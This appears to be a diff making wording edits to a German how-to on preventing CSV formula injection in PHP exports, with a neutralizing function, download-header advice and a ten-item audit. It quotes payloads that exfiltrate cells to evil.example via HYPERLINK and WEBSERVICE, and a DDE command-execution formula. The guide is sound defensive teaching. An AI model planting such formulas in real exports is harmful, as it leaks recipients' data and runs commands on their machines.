@@ -1,8 +1,8 @@
 # How-to: CSV-/Tabellenkalkulations-Formel-Injection beim Export verhindern
 
-Wenn Ihre API benutzergelieferte Daten als CSV exportiert, liegt die Gefahr nicht auf Ihrem Server — sie liegt in der **Tabellenkalkulation des Empfängers**. Excel, Google Sheets und LibreOffice behandeln eine Zelle, deren Text mit `=`, `+`, `-`, `@`, einem Tabulator (`\t`) oder einem Wagenrücklauf (`\r`) beginnt, als **Formel**. Ein Angreifer, der eine Zeichenkette wie `=cmd|'/c calc'!A0` oder `=HYPERLINK("https://evil.example/?"&A1)` in Ihre Datenbank bekommt, sorgt dafür, dass sie ausgeführt (DDE) oder die Zeile exfiltriert wird, wenn ein Administrator die exportierte Datei öffnet.
+Wenn Ihre API benutzergelieferte Daten als CSV exportiert, liegt die Gefahr nicht auf Ihrem Server — sie liegt in der **Tabellenkalkulation des Empfängers**. Excel, Google Sheets und LibreOffice behandeln eine Zelle, deren Text mit `=`, `+`, `-`, `@`, einem Tabulator (`\t`) oder einem Wagenrücklauf (`\r`) beginnt, als **Formel**. Ein Angreifer, der eine Zeichenkette wie `=cmd|'/c calc'!A0` oder `=HYPERLINK("https://evil.example/?"&A1)` in Ihre Datenbank bekommt, kann damit einen Befehl ausführen lassen (über DDE) oder die Zeile exfiltrieren, sobald ein Administrator die exportierte Datei öffnet.
 
-Dies ist **CSV-Injection** (auch Formel-Injection genannt). Es ist ein *Ausgabe-Kodierungs*-Problem an der Exportgrenze — verschieden von [SQL-Injection](sql-injection.md) (ein Abfrageproblem) und von [CSV-Massenimport](csv-bulk-import.md) (ein Eingabeproblem).
+Dies ist **CSV-Injection** (auch Formel-Injection genannt). Es ist ein *Ausgabe-Kodierungs*-Problem an der Exportgrenze — zu unterscheiden von [SQL-Injection](sql-injection.md) (ein Abfrageproblem) und von [CSV-Massenimport](csv-bulk-import.md) (ein Eingabeproblem).
 
 **Voraussetzung**: Sie haben einen Endpunkt, der Zeilen als CSV zurückgibt.
 
@@ -10,23 +10,23 @@ Dies ist **CSV-Injection** (auch Formel-Injection genannt). Es ist ein *Ausgabe-
 
 ## 1. Der Angriff
 
-Speichern Sie dies als völlig gültigen „Anzeigenamen", exportieren Sie dann die Tabelle als CSV und öffnen Sie sie in Excel:
+Speichern Sie dies als völlig gültigen „Anzeigenamen“, exportieren Sie dann die Tabelle als CSV und öffnen Sie sie in Excel:
 
 ```
 =HYPERLINK("https://evil.example/leak?d="&A1&A2, "Click for refund")
 ```
 
-- `=...HYPERLINK...` — exfiltriert benachbarte Zellen zu einer Angreifer-URL beim Anklicken.
+- `=...HYPERLINK...` — exfiltriert beim Anklicken benachbarte Zellen an eine vom Angreifer kontrollierte URL.
 - `=WEBSERVICE("https://evil.example/?"&A1)` — exfiltriert **ohne Klick** in älterem Excel.
 - `=cmd|'/c calc'!A0` — DDE; kann nach einem Bestätigungsdialog einen lokalen Befehl ausführen.
 
-Nichts davon berührt Ihren Server. Ihre Validierung war erfolgreich, Ihr SQL war parametrisiert — und dennoch haben Sie einen funktionierenden Exploit innerhalb einer „gültigen" CSV ausgeliefert.
+Nichts davon berührt Ihren Server. Ihre Validierung war erfolgreich, Ihr SQL war parametrisiert — und dennoch haben Sie einen funktionierenden Exploit innerhalb einer „gültigen“ CSV ausgeliefert.
 
 ---
 
 ## 2. Die Lösung: das führende Zeichen neutralisieren
 
-Die von OWASP empfohlene Baseline: Wenn ein Zellenwert mit einem gefährlichen Zeichen beginnt **und keine reine Zahl ist**, stellen Sie ihm ein einzelnes Anführungszeichen (`'`) voran. Excel rendert die Zelle dann als wörtlichen Text.
+Die von OWASP empfohlene Baseline: Wenn ein Zellenwert mit einem gefährlichen Zeichen beginnt **und keine reine Zahl ist**, stellen Sie ihm ein einfaches Anführungszeichen (`'`) voran. Excel rendert die Zelle dann als wörtlichen Text.
 
 ```php
 /**
@@ -49,7 +49,7 @@ function neutralizeCsvCell(string $value): string
 }
 ```
 
-Der `!is_numeric()`-Schutz ist der Teil, den die meisten Implementierungen falsch machen: Das blinde Voranstellen vor jedem `-`/`+` verwandelt die legitime Zahl `-50` in den Text `'-50` und zerstört Summen in der Tabelle des Empfängers. Zahlen passieren unverändert; nur formelförmige Zeichenketten werden in Anführungszeichen gesetzt.
+Der `!is_numeric()`-Schutz ist der Teil, den die meisten Implementierungen falsch machen: Wird jedem `-`/`+` blind ein Präfix vorangestellt, wird aus der legitimen Zahl `-50` der Text `'-50`, und Summen in der Tabelle des Empfängers stimmen nicht mehr. Zahlen passieren unverändert; nur formelförmigen Zeichenketten wird ein `'` vorangestellt.
 
 ---
 
@@ -84,7 +84,7 @@ he said "hi"               → "he said ""hi"""
 
 ## 4. Als Download-Antwort zurückgeben
 
-Bauen Sie die PSR-7-Antwort im Handler. Zwei weitere Details auf Header-Ebene sind wichtig:
+Bauen Sie die PSR-7-Antwort im Handler. Drei weitere Details sind wichtig:
 
 ```php
 $filename = 'export-' . date('Ymd') . '.csv';
@@ -97,7 +97,7 @@ return $responseFactory->createResponse(200)
     ->withBody($streamFactory->createStream("\u{FEFF}" . $csv));
 ```
 
-- **`Content-Disposition: attachment`** erzwingt einen Download, anstatt den Browser die Bytes rendern zu lassen (verteidigt gegen Content-Sniffing).
+- **`Content-Disposition: attachment`** erzwingt einen Download, anstatt den Browser die Bytes rendern zu lassen (schützt vor Content-Sniffing).
 - **`filename`-Sanitisierung** — interpolieren Sie niemals einen benutzergesteuerten Namen, ohne `\r`, `\n` und `"` zu entfernen; andernfalls wird er zu einem Header-Injection-Vektor.
 - **BOM (`\u{FEFF}`)** — optional; sorgt dafür, dass Excel UTF-8 korrekt öffnet. Es hat keinen Einfluss auf die Injection-Abwehr.
 
@@ -117,7 +117,7 @@ Halten Sie die Neutralisierung in der Exportschicht (ein kleines `CsvWriter`-Val
 ### V-02 — DDE-Befehlsausführung (`=cmd|...`) ✅ SICHER
 
 **Risiko**: `=cmd|'/c calc'!A0` löst DDE aus und kann einen lokalen Befehl ausführen.
-**Befund**: SICHER — der Payload beginnt mit `=` und ist nicht numerisch, also wird er in Anführungszeichen gesetzt (`"'=cmd|'/c calc'!A0"`).
+**Befund**: SICHER — der Payload beginnt mit `=` und ist nicht numerisch, also wird ihm ein `'` vorangestellt (`"'=cmd|'/c calc'!A0"`).
 
 ---
 
@@ -138,7 +138,7 @@ Halten Sie die Neutralisierung in der Exportschicht (ein kleines `CsvWriter`-Val
 ### V-05 — Tabulator-/Wagenrücklauf-Präfix-Umgehung ✅ SICHER
 
 **Risiko**: Ein führendes `\t` oder `\r` wird von einigen Parsern entfernt und legt darunter ein `=` frei (`\t=1+1`).
-**Befund**: SICHER — `\t` und `\r` sind selbst in der `$dangerous`-Menge, sodass die gesamte Zelle vor jeglichem Entfernen in Anführungszeichen gesetzt wird.
+**Befund**: SICHER — `\t` und `\r` sind selbst in der `$dangerous`-Menge, sodass der Zelle ein `'` vorangestellt wird, bevor irgendetwas entfernt wird.
 
 ---
 
@@ -165,15 +165,15 @@ Halten Sie die Neutralisierung in der Exportschicht (ein kleines `CsvWriter`-Val
 
 ### V-09 — Legitime negative Zahlen verstümmelt ✅ SICHER (Korrektheit)
 
-**Risiko**: Übereifrige Neutralisierung verwandelt `-50` in den Text `'-50` und beschädigt nachgelagerte Summen.
+**Risiko**: Übereifrige Neutralisierung verwandelt `-50` in den Text `'-50` und verfälscht nachgelagerte Summen.
 **Befund**: SICHER — der `!is_numeric()`-Schutz lässt wohlgeformte Zahlen (`-50`, `+1`, `-5e3`) unverändert passieren.
 
 ---
 
 ### V-10 — Abwehrzentralisierung ✅ SICHER
 
-**Risiko**: Pro-Handler-Ad-hoc-CSV-Erstellung lässt einen Endpunkt die Neutralisierung vergessen.
-**Befund**: SICHER (by design) — die Neutralisierung lebt in einer einzigen Exportschicht, angewendet via `array_map`, sodass jede Spalte jedes Exports abgedeckt ist.
+**Risiko**: Wird CSV in jedem Handler ad hoc erzeugt, kann die Neutralisierung an einem Endpunkt vergessen werden.
+**Befund**: SICHER (by design) — die Neutralisierung liegt in einer einzigen Exportschicht und wird per `array_map` angewendet, sodass jede Spalte jedes Exports abgedeckt ist.
 
 ---
 
@@ -192,12 +192,12 @@ Halten Sie die Neutralisierung in der Exportschicht (ein kleines `CsvWriter`-Val
 | V-09 | Verstümmelung negativer Zahlen | ✅ SICHER |
 | V-10 | Abwehrzentralisierung | ✅ SICHER |
 
-**10 SICHER, 0 EXPONIERT.** Keine kritischen Befunde. Die Regel zum Neutralisieren des führenden Zeichens (mit einem numerischen Schutz) plus RFC-4180-Quoting und eine `attachment`-Download-Antwort schließen die CSV-Injection-Angriffsfläche. Der eine verbleibende Vorbehalt ist menschlicher Natur: Das neutralisierende `'` ist in einigen Nicht-Tabellenkalkulations-CSV-Parsern als führendes Apostroph sichtbar — akzeptabel, da die Alternative Codeausführung in der Tabellenkalkulation des Empfängers wäre.
+**10 SICHER, 0 EXPONIERT.** Keine kritischen Befunde. Die Regel zum Neutralisieren des führenden Zeichens (mit einem numerischen Schutz) plus RFC-4180-Quoting und eine `attachment`-Download-Antwort schließen die CSV-Injection-Angriffsfläche. Der einzige verbleibende Vorbehalt ist kosmetischer Natur: Das neutralisierende `'` ist in einigen Nicht-Tabellenkalkulations-CSV-Parsern als führendes Apostroph sichtbar — akzeptabel, da die Alternative Codeausführung in der Tabellenkalkulation des Empfängers wäre.
 
 ---
 
 ## Verwandte Anleitungen
 
-- [CSV-Massenimport](csv-bulk-import.md) — die Eingabeseite (partieller Erfolg, Duplikaterkennung)
+- [CSV-Massenimport](csv-bulk-import.md) — die Eingabeseite (Teilerfolg, Duplikaterkennung)
 - [Datenexport-API](data-export-api.md) — asynchroner token-geschützter Export-Ablauf
 - [SQL-Injection-Abwehr](sql-injection.md) — die abfrageseitige Injection-Klasse
